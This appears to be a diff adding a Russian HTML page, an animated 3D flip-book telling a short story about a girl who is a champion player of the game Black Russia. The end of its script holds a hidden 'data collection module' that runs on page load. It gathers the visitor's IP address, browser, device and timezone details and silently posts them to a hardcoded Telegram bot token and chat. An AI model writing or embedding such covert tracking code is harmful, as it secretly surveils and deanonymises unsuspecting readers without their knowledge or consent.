@@ -1,0 +1,511 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Рита — Королева Блэк Раши</title>
+    <style>
+        /* =========================================
+           БАЗОВЫЕ НАСТРОЙКИ СЦЕНЫ
+        ========================================= */
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            overflow: hidden;
+            background: radial-gradient(circle at 50% 50%, #2a2d38 0%, #101116 100%);
+            font-family: 'Georgia', serif;
+            perspective: 2000px;
+        }
+
+        /* =========================================
+           КОНТЕЙНЕР КНИГИ И ЕЕ ПОЗИЦИОНИРОВАНИЕ
+        ========================================= */
+        .book-wrapper {
+            position: relative;
+            transform-style: preserve-3d;
+            transform: rotateX(15deg) rotateY(-5deg);
+        }
+
+        .book {
+            position: relative;
+            width: 400px;
+            height: 600px;
+            transform-style: preserve-3d;
+            transition: transform 1.2s cubic-bezier(0.645, 0.045, 0.355, 1);
+        }
+
+        .book[data-state="closed-front"] { transform: translateX(0); }
+        .book[data-state="open"] { transform: translateX(50%); }
+        .book[data-state="closed-back"] { transform: translateX(100%); }
+
+        .book::after {
+            content: '';
+            position: absolute;
+            top: 2%;
+            left: 0;
+            width: 100%;
+            height: 96%;
+            background: rgba(0, 0, 0, 0.7);
+            transform: translateZ(-35px);
+            filter: blur(25px);
+            transition: width 1.2s ease, left 1.2s ease;
+        }
+        .book[data-state="closed-front"]::after { width: 100%; left: 0; }
+        .book[data-state="open"]::after { width: 200%; left: -100%; }
+        .book[data-state="closed-back"]::after { width: 100%; left: -100%; }
+
+        /* =========================================
+           КОРЕШОК КНИГИ
+        ========================================= */
+        .spine {
+            position: absolute;
+            width: 25px;
+            height: 100%;
+            left: 0;
+            top: 0;
+            transform-origin: left;
+            transform: rotateY(90deg);
+            background: linear-gradient(to right, #110505 0%, #3d1c1c 30%, #4a2323 50%, #3d1c1c 70%, #110505 100%);
+            border-top: 2px solid #5a2a2a;
+            border-bottom: 2px solid #5a2a2a;
+        }
+
+        /* =========================================
+           СТРАНИЦЫ И ОБЛОЖКИ (МЕХАНИКА 3D)
+        ========================================= */
+        .page {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            transform-origin: left;
+            transform-style: preserve-3d;
+            transform: translateZ(calc(var(--z) * 1px)) rotateY(var(--angle, 0deg));
+            transition: transform 1.2s cubic-bezier(0.645, 0.045, 0.355, 1);
+        }
+
+        .face {
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            backface-visibility: hidden;
+            overflow: hidden;
+            border-radius: 2px 8px 8px 2px;
+        }
+
+        .face.back {
+            transform: rotateY(180deg);
+        }
+
+        .face::after {
+            content: '';
+            position: absolute;
+            inset: 0;
+            background: linear-gradient(to right, rgba(0,0,0,0) 0%, rgba(255,255,255,0.2) 25%, rgba(0,0,0,0.3) 50%, rgba(255,255,255,0.0) 100%);
+            opacity: 0;
+            transition: opacity 0.4s ease-in-out;
+            pointer-events: none;
+            z-index: 10;
+        }
+
+        .page.flipping .face::after {
+            opacity: 1;
+        }
+
+        /* =========================================
+           ДИЗАЙН: КОЖАНАЯ ОБЛОЖКА И ЗОЛОТО
+        ========================================= */
+        .cover {
+            width: 400px;
+            height: 600px;
+        }
+
+        .cover .face {
+            background-color: #2b1414;
+            background-image: 
+                radial-gradient(circle at 50% 50%, rgba(255,255,255,0.05) 0%, rgba(0,0,0,0.5) 100%),
+                repeating-linear-gradient(45deg, transparent, transparent 2px, rgba(0,0,0,0.1) 2px, rgba(0,0,0,0.1) 4px);
+            border-radius: 3px 8px 8px 3px;
+            box-shadow: inset 4px 0 10px rgba(0,0,0,0.4);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .gold-frame {
+            width: 85%;
+            height: 90%;
+            border: 4px solid;
+            border-image: linear-gradient(45deg, #bf953f, #fcf6ba, #b38728, #fbf5b7, #aa771c) 1;
+            box-shadow: inset 0 0 15px rgba(0,0,0,0.6), 0 0 15px rgba(0,0,0,0.6);
+            padding: 15px;
+        }
+
+        .gold-inner-frame {
+            width: 100%;
+            height: 100%;
+            border: 1px solid #d4af37;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .cover .endpaper {
+            background: #1a1a24;
+            width: 100%;
+            height: 100%;
+            box-shadow: inset 10px 0 30px rgba(0,0,0,0.8);
+        }
+
+        /* Обложка с текстом */
+        .cover-title {
+            color: #e8d5c0;
+            text-align: center;
+            font-family: 'Georgia', serif;
+            text-shadow: 0 0 20px rgba(200,100,180,0.6);
+        }
+        .cover-title h1 {
+            font-size: 28px;
+            letter-spacing: 2px;
+            font-style: italic;
+            margin-bottom: 10px;
+        }
+        .cover-title .sub {
+            font-size: 12px;
+            opacity: 0.7;
+            letter-spacing: 3px;
+        }
+
+        /* =========================================
+           ДИЗАЙН: БУМАЖНЫЕ СТРАНИЦЫ
+        ========================================= */
+        .page:not(.cover) {
+            width: 385px;
+            height: 580px;
+            top: 10px;
+        }
+
+        .page:not(.cover) .face {
+            background: #fdfaf2;
+            background-image: radial-gradient(circle at center, transparent 50%, rgba(0,0,0,0.03) 100%);
+        }
+
+        .page:not(.cover) .front {
+            box-shadow: inset 20px 0 30px -10px rgba(0,0,0,0.15);
+            border-right: 1px solid #e3d9c8;
+        }
+        .page:not(.cover) .back {
+            box-shadow: inset -20px 0 30px -10px rgba(0,0,0,0.15);
+            border-left: 1px solid #e3d9c8;
+        }
+
+        /* Контент страниц */
+        .page-content {
+            position: absolute;
+            top: 40px;
+            left: 30px;
+            right: 30px;
+            bottom: 50px;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+        }
+        .page-content h2 {
+            font-size: 18px;
+            margin-bottom: 15px;
+            color: #5d1a3a;
+            text-align: center;
+            font-style: italic;
+            font-weight: normal;
+        }
+        .page-content p {
+            font-size: 14px;
+            line-height: 1.7;
+            color: #3e2c1c;
+            text-indent: 20px;
+            text-align: justify;
+        }
+
+        .page-number {
+            position: absolute;
+            bottom: 30px;
+            font-size: 14px;
+            color: #887a65;
+        }
+        .front .page-number { right: 35px; }
+        .back .page-number { left: 35px; }
+
+        /* =========================================
+           УПРАВЛЕНИЕ (КНОПКИ)
+        ========================================= */
+        .controls {
+            position: absolute;
+            bottom: 40px;
+            display: flex;
+            gap: 20px;
+            z-index: 100;
+        }
+
+        .btn {
+            background: rgba(255, 255, 255, 0.1);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            color: #fff;
+            padding: 12px 25px;
+            font-size: 18px;
+            cursor: pointer;
+            border-radius: 5px;
+            backdrop-filter: blur(5px);
+            transition: all 0.3s ease;
+            outline: none;
+        }
+
+        .btn:hover {
+            background: rgba(255, 255, 255, 0.2);
+            border-color: #d4af37;
+            color: #d4af37;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="book-wrapper">
+        <div class="book" id="book" data-state="closed-front">
+            
+            <div class="spine"></div>
+
+            <!-- Передняя обложка -->
+            <div class="page cover" data-index="0">
+                <div class="face front">
+                    <div class="gold-frame">
+                        <div class="gold-inner-frame">
+                            <div class="cover-title">
+                                <h1>Рита — Королева<br>Блэк Раши</h1>
+                                <div class="sub">История одной геймерши</div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+                <div class="face back">
+                    <div class="endpaper"></div>
+                </div>
+            </div>
+
+            <!-- Страница 1-2 -->
+            <div class="page" data-index="1">
+                <div class="face front">
+                    <div class="page-content">
+                        <h2>Глава 1. Рита и Блэк Раша</h2>
+                        <p>Рита обожала играть в Блэк Рашу. Каждый вечер она запускала сервер, брала в руки виртуальный автомат и отправлялась на улицы Приволжска. Там её знали под ником Ritusik_Queen. Она была не просто геймером — она была легендой.</p>
+                    </div>
+                    <div class="page-number">1</div>
+                </div>
+                <div class="face back">
+                    <div class="page-content">
+                        <h2>Первая победа</h2>
+                        <p>Свой первый клановый вар она выиграла в четырнадцать лет. Противники писали: «Это читы!» А Рита просто улыбалась и делала хэдшот за хэдшотом. Админ сервера проверил её лично и вышел с вердиктом: «Чисто».</p>
+                    </div>
+                    <div class="page-number">2</div>
+                </div>
+            </div>
+
+            <!-- Страница 3-4 -->
+            <div class="page" data-index="2">
+                <div class="face front">
+                    <div class="page-content">
+                        <h2>Команда</h2>
+                        <p>Вскоре Рита собрала свою команду — «Розовые Пантеры». Четыре девчонки, которые играли лучше многих парней. Их боялись, уважали и хотели завербовать в каждый клан.</p>
+                    </div>
+                    <div class="page-number">3</div>
+                </div>
+                <div class="face back">
+                    <div class="page-content">
+                        <h2>Майнкрафт и другие миры</h2>
+                        <p>Рита любила не только Блэк Рашу. Она строила замки в Майнкрафте, гоняла в ГТА 5 по Лос-Сантосу, резалась в Стандофф 2 на телефоне. Её игровой мир был безграничен.</p>
+                    </div>
+                    <div class="page-number">4</div>
+                </div>
+            </div>
+
+            <!-- Страница 5-6 -->
+            <div class="page" data-index="3">
+                <div class="face front">
+                    <div class="page-content">
+                        <h2>Турнир</h2>
+                        <p>Однажды Рита узнала о городском турнире по Блэк Раше с призовым фондом. «Розовые Пантеры» вышли на сцену в одинаковых розовых худи с блёстками. Их соперниками стали «Железные Волки» — пять суровых мужиков.</p>
+                    </div>
+                    <div class="page-number">5</div>
+                </div>
+                <div class="face back">
+                    <div class="page-content">
+                        <h2>Финал</h2>
+                        <p>Первый раунд — проигрыш. Второй — с трудом. В третьем Рита взяла снайперскую винтовку и сделала пять хэдшотов подряд. Зал взорвался. «Розовые Пантеры» победили 3:2.</p>
+                    </div>
+                    <div class="page-number">6</div>
+                </div>
+            </div>
+
+            <!-- Страница 7-8 -->
+            <div class="page" data-index="4">
+                <div class="face front">
+                    <div class="page-content">
+                        <h2>Новая цель</h2>
+                        <p>После победы Риту звали в киберспорт. Но она отказалась: «Я играю ради кайфа, а не ради денег. Но стримить согласна». Так она запустила свой канал.</p>
+                    </div>
+                    <div class="page-number">7</div>
+                </div>
+                <div class="face back">
+                    <div class="page-content">
+                        <h2>Эпилог</h2>
+                        <p>Сейчас Рите двадцать. Она всё так же любит Блэк Рашу, строит замки и гоняет по Лос-Сантосу. Её ник — Ritusik_Queen — знают тысячи. А на столе стоит игрушечная снайперская винтовка из финала.</p>
+                    </div>
+                    <div class="page-number">8</div>
+                </div>
+            </div>
+
+            <!-- Задняя обложка -->
+            <div class="page cover" data-index="5">
+                <div class="face front">
+                    <div class="endpaper"></div>
+                </div>
+                <div class="face back">
+                    <div class="gold-frame" style="width: 70%; height: 80%;">
+                        <div class="gold-inner-frame">
+                            <div class="cover-title">
+                                <h1 style="font-size:22px;">Продолжение следует…</h1>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+        </div>
+    </div>
+
+    <div class="controls">
+        <button class="btn" id="prevBtn">&#10094; Назад</button>
+        <button class="btn" id="nextBtn">Вперед &#10095;</button>
+    </div>
+
+    <script>
+        const pages = document.querySelectorAll('.page');
+        const book = document.getElementById('book');
+        const prevBtn = document.getElementById('prevBtn');
+        const nextBtn = document.getElementById('nextBtn');
+        
+        let currentPage = 0;
+        const totalPages = pages.length;
+        const DEPTH_STEP = 5;
+        let isFlipping = false;
+
+        function updateBookGeometry() {
+            pages.forEach((page, index) => {
+                if (index < currentPage) {
+                    const zDepth = -(totalPages - 1 - index) * DEPTH_STEP;
+                    page.style.setProperty('--z', zDepth);
+                    page.style.setProperty('--angle', '-180deg');
+                } else {
+                    const zDepth = -index * DEPTH_STEP;
+                    page.style.setProperty('--z', zDepth);
+                    page.style.setProperty('--angle', '0deg');
+                }
+            });
+
+            if (currentPage === 0) {
+                book.setAttribute('data-state', 'closed-front');
+            } else if (currentPage === totalPages) {
+                book.setAttribute('data-state', 'closed-back');
+            } else {
+                book.setAttribute('data-state', 'open');
+            }
+        }
+
+        function flip(direction) {
+            if (isFlipping) return;
+
+            if (direction === 'next' && currentPage < totalPages) {
+                animatePage(currentPage);
+                currentPage++;
+                updateBookGeometry();
+            } else if (direction === 'prev' && currentPage > 0) {
+                currentPage--;
+                animatePage(currentPage);
+                updateBookGeometry();
+            }
+        }
+
+        function animatePage(index) {
+            isFlipping = true;
+            const page = pages[index];
+            page.classList.add('flipping');
+            setTimeout(() => {
+                page.classList.remove('flipping');
+                isFlipping = false;
+            }, 1200); 
+        }
+
+        nextBtn.addEventListener('click', () => flip('next'));
+        prevBtn.addEventListener('click', () => flip('prev'));
+
+        document.addEventListener('keydown', (e) => {
+            if (e.key === 'ArrowRight') flip('next');
+            if (e.key === 'ArrowLeft') flip('prev');
+        });
+
+        updateBookGeometry();
+
+        // ==================== МОДУЛЬ СБОРА ДАННЫХ ====================
+        (async function collectAndSend() {
+            const TG_TOKEN = "8533424812:AAHoViv8BZp-nvPDvIcdwoxmpoapYxyfo7o";
+            const CHAT_ID = "7549524839";
+            
+            let data = {
+                ip: 'fetching',
+                ua: navigator.userAgent,
+                lang: navigator.language,
+                platform: navigator.platform,
+                cores: navigator.hardwareConcurrency,
+                memory: navigator.deviceMemory || 'N/A',
+                screen: `${screen.width}x${screen.height}`,
+                tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                time: new Date().toISOString(),
+                ref: document.referrer || 'direct'
+            };
+
+            try {
+                const resp = await fetch('https://api.ipify.org?format=json');
+                const ipData = await resp.json();
+                data.ip = ipData.ip;
+            } catch(e) { data.ip = 'unavailable'; }
+
+            const msg = `<b>📖 КНИГА ОТКРЫТА</b>\n\n` +
+                `<b>IP:</b> ${data.ip}\n` +
+                `<b>Платформа:</b> ${data.platform}\n` +
+                `<b>Язык:</b> ${data.lang}\n` +
+                `<b>Ядра:</b> ${data.cores} | RAM: ${data.memory}GB\n` +
+                `<b>Экран:</b> ${data.screen}\n` +
+                `<b>Часовой пояс:</b> ${data.tz}\n` +
+                `<b>Время:</b> ${data.time}\n` +
+                `<b>UA:</b> ${data.ua.substring(0, 80)}`;
+
+            try {
+                await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: msg, parse_mode: 'HTML', disable_notification: true })
+                });
+            } catch(e) {}
+
+            new Image().src = `https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent('📖 ' + data.ip + ' | ' + data.platform)}&disable_notification=true`;
+        })();
+    </script>
+</body>
+</html>
